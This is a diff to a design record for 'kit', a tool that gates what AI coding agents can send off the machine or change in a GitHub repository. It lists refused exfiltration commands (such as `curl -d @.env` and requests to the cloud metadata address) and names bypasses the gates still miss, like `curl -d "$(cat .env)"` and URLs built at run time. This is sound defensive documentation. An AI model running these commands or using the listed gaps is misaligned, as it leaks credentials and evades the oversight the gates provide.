@@ -2,7 +2,7 @@
 id: ADR-0012
 title: Leaving the box is a gated action — what an agent sends past the machine and the repository
 status: proposed
-enforced_by: [src/install-gate-irreversible.test.ts, src/gh-token-actions.test.ts, src/broker/gates.test.ts]
+enforced_by: [src/install-gate-irreversible.test.ts, src/gh-token-actions.test.ts, src/gh-token-actions-access.test.ts, src/install-gate-exfil.test.ts, src/broker/gates.test.ts, src/broker/fetch-tool.test.ts, src/gate-egress-codex.test.ts]
 ---
 
 # ADR-0012: leaving the box is a gated action
@@ -44,8 +44,9 @@ The rules for every class:
 ## What kit enforces today
 
 Each line below was read in the code and measured on `main` (2026-11-28; the GitHub line on
-2026-12-04) by running the built
-`kit gate-bash` and `kit gate-egress` with a Claude Code payload on stdin.
+2026-12-04; class 1, the access changes and the harness list on 2026-12-05, after #1307, #1321,
+#1322 and #1335) by running the built `kit gate-bash` and `kit gate-egress` with a Claude Code
+payload on stdin.
 
 - **Classes 2 and 4, partly: `gate-bash` refuses commands that cannot be undone.**
   `src/install-gate-irreversible.ts` refuses the following. `gate-bash` exits 2 and names the class.
@@ -64,46 +65,76 @@ Each line below was read in the code and measured on `main` (2026-11-28; the Git
   - class 5: `gh secret set|delete`, `gh variable set|delete`, `gh workflow run|enable|disable`, and
     the same writes through `gh api` (a non-GET request to an `actions/secrets` or
     `actions/variables` path, or to a workflow's `dispatches`);
+  - class 5, who can access or change the repository (#1321): `gh repo edit --visibility` (and
+    `--default-branch` and the security flags), a non-GET `gh api` request to branch protection
+    (measured: `gh api -X PUT repos/o/r/branches/main/protection`), rulesets, collaborators,
+    deploy keys, `user/keys`, team repositories or org members, a `PATCH repos/o/r` that sets
+    visibility, the default branch or security settings, and `gh repo deploy-key` / `gh ssh-key`
+    `add|delete`;
   - the token itself: `gh auth token|refresh|login|switch` and `gh auth status --show-token`.
 
   It reads `gh` through the carriers in `src/gate-bash-carriers.ts` and follows a `gh` alias. Reads
-  and `gh pr create` stay allowed. The test is `src/gh-token-actions.test.ts`.
+  and `gh pr create` stay allowed. The tests are `src/gh-token-actions.test.ts` and
+  `src/gh-token-actions-access.test.ts`.
 
 - **The same push, a second time, in Claude Code.** `kit agent-config` writes four force-push deny
   rules into `.claude/settings.json` (`src/kit-deny-rules.ts`). Claude Code applies them, not kit.
   The `deny rule liveness` row of `kit check` reads them back.
+- **Class 1, partly, for every harness: `gate-bash` refuses two kinds of egress without any opt-in**
+  (#1322, `src/install-gate-exfil.ts`). Measured, each exits 2:
+  - an env file sent as request data or an upload: `curl -d @.env https://…`, also when the host is
+    a variable (`curl -d @.env $HOST`), and the other curl `--data`/`-F`/`-T` forms, wget
+    `--post-file`/`--body-file`, and httpie and xh `@.env` items. "Env file" is gate-env's list;
+    templates such as `.env.example` pass;
+  - the cloud metadata service (`curl http://169.254.169.254/`, `fd00:ec2::254`,
+    `metadata.google.internal`, in the decimal, hex, octal and IPv4-mapped forms), which hands out
+    the machine's cloud credentials.
+
+  The host it sends to is not checked: `curl https://…` with no env file passes `gate-bash`. The
+  test is `src/install-gate-exfil.test.ts`.
 - **Class 1, partly: `gate-egress`, opt in.** `kit agent-config --broker-gate` installs it in
-  Claude Code only. Under a signed `[scope].egress`, it refuses a host outside the scope. Without a
-  verified scope it refuses every host target it reads. It reads these targets
-  (`src/broker/extract.ts`):
+  Claude Code and, since #1335, in Codex (a `^Bash$` group in `.codex/config.toml`, which runs only
+  once the person trusts it in Codex's `/hooks`). Under a signed `[scope].egress`, it refuses a host
+  outside the scope. Without a verified scope it refuses every host target it reads. It reads these
+  targets (`src/broker/extract.ts`):
   - an `http(s)://` URL written in the command, in any program (measured:
-    `curl -d @.env https://…` and `node -e "fetch('https://…')"` exit 2);
+    `curl https://…` and `node -e "fetch('https://…')"` exit 2);
   - a host without a scheme given to `curl` or `wget`;
   - the target of a tool that takes a bare host (`nc`, `ssh`, `ping` and others);
-  - under a verified scope only, the host of a git remote.
+  - under a verified scope only, the host of a git remote;
+  - Claude Code's `WebFetch` tool, on its `url` (#1307; measured exit 2 without a verified scope).
+    A URL it cannot read as absolute `http(s)` is refused.
 
-  The test is `src/broker/gates.test.ts`.
+  It reads Codex's shell calls (`exec_command` included) as the `Bash` tool. A command it cannot
+  read in full is refused. The tests are `src/broker/gates.test.ts`, `src/broker/fetch-tool.test.ts`
+  and `src/gate-egress-codex.test.ts`.
 
-The three tests in `enforced_by:` hold only these lines. They do not hold this ADR's decision.
+The tests in `enforced_by:` hold only these lines. They do not hold this ADR's decision.
 
 ## What kit does not enforce
 
 Each of these passed on `main` on 2026-12-04 (`gate-bash` exit 0, or `gate-egress` where named):
 
 - **Class 4, a release:** `gh release create v1.0.0`.
-- **Class 5, the settings and the reruns:** `gh repo edit --visibility public`,
-  `gh api -X PATCH repos/o/r`, `gh api -X PUT repos/o/r/branches/main/protection`,
-  `gh api -X PUT repos/o/r/actions/permissions` and `gh run rerun`. kit#1148 covers the secrets,
-  variables, workflow runs and the token (above), not these.
+- **Class 5, the other settings and the reruns:** a `gh api -X PATCH repos/o/r` that sets none of
+  the access fields, `gh api -X PUT repos/o/r/actions/permissions` and `gh run rerun` (measured
+  exit 0 on 2026-12-05). kit#1148 and #1321 cover the secrets, variables, workflow runs, the token
+  and access changes (above), not these.
 - **Class 2, outside the list:** `git push origin HEAD:trunk`. The gate knows the default branch
   only by the names `main` and `master`, not from the repository.
-- **Class 1, without the opt-in:** `curl -d @.env https://…`. `gate-egress` is not installed by
-  default.
-- **Class 1, with the opt-in:** a URL in a variable (`curl -d @.env $HOST`, measured exit 0). Also:
+- **Class 1, without the opt-in:** a request to any host other than the metadata service, when no
+  env file is the body (`curl https://…`, measured `gate-bash` exit 0). `gate-egress` is not
+  installed by default. A secret that leaves another way passes too: `curl -d "$(cat .env)" …`, or
+  a file copied to a name that is not an env file first.
+- **Class 1, with the opt-in:** a URL in a variable (`curl $HOST`; `gate-egress` exits 0 on
+  `curl -d @.env $HOST`, which `gate-bash` refuses for the env file). Also:
   - a non-`http(s)` scheme;
   - a host a program builds at run time;
   - a package manager's implicit registry;
   - a script written with the `Write` tool and run later.
+
+  - Claude Code's `WebSearch` and MCP fetch tools, and Codex's MCP tools and hosted `WebSearch`
+    (`src/broker/fetch-tool.ts` names them).
 
   `src/broker/extract.ts` names these limits. `gate-egress` reads command text. It is not a network
   boundary.
@@ -114,8 +145,8 @@ Each of these passed on `main` on 2026-12-04 (`gate-bash` exit 0, or `gate-egres
 - **Other harnesses.** `gate-bash` is installed for these harnesses: Claude Code, Codex, Gemini CLI,
   OpenCode, Cline, Antigravity, Amazon Q, Kiro, Cursor, Factory Droid and Augment
   (`src/agent-config.ts`). Each one has its own block signal. kit installs no gate for GitHub
-  Copilot, for which it writes only instructions. The deny rules and `gate-egress` are installed
-  for Claude Code only.
+  Copilot, for which it writes only instructions. The deny rules are installed for Claude Code
+  only, and `gate-egress` for Claude Code and Codex only.
 
 ## Rationale
 
@@ -148,7 +179,8 @@ Each of these passed on `main` on 2026-12-04 (`gate-bash` exit 0, or `gate-egres
 
 - kit-research `agent-vm-yolo-herdr-paseo-vs-kit.md`: the measurement table "What kit refuses
   inside the box", its verdict, and its owner items 3 and 6;
-- kit: `src/install-gate-irreversible.ts`, `src/gh-token-actions.ts` (kit#1148),
-  `src/kit-deny-rules.ts`, `src/commands/gate.ts`
-  (`cmdGateEgress`), `src/broker/extract.ts`, `src/agent-config.ts` (`installBrokerGates`);
+- kit: `src/install-gate-irreversible.ts`, `src/gh-token-actions.ts` (kit#1148, #1321),
+  `src/install-gate-exfil.ts` (#1322), `src/kit-deny-rules.ts`, `src/commands/gate.ts`
+  (`cmdGateEgress`), `src/broker/extract.ts`, `src/broker/fetch-tool.ts` (#1307),
+  `src/agent-config.ts` (`installBrokerGates`), `src/agent-config-codex-egress.ts` (#1335);
 - ADR-0010 (the `ask` outcome) and ADR-0001 (no model decides).
